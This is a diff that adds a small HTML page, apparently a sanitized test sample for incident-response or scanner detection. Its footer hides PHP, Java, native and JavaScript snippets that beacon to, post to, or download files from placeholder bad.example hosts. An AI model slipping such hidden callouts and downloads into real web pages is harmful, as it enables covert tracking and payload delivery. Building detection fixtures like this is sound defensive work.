@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#159)</title></head>
+<body>
+<footer>
+  <?php
+  $x = new COM("Msxml2.ServerXMLHTTP.6.0");
+  $x->Open("GET", "https://m159-php-msxml-open.bad.example/x");
+  $y = new COM("Microsoft.XMLHTTP");
+  $y->Open("POST", "https://m159-php-msxml-microsoft.bad.example/y");
+  ?>
+  // Java Desktop leftover
+  Desktop.getDesktop().browse(new URI("https://m159-java-desktop-browse.bad.example/open"));
+  // URLMON cache download leftover
+  URLDownloadToCacheFileA(NULL, "https://m159-native-urldownloadcache.bad.example/c.bin", buf, 260, 0, NULL);
+  <script>
+  navigator.sendBeacon(`https://m159-js-sendbeacon-tpl.bad.example/b`);
+  cache.add("https://m159-js-cache-add.bad.example/sw.js");
+  </script>
+</footer>
+</body>
+</html>
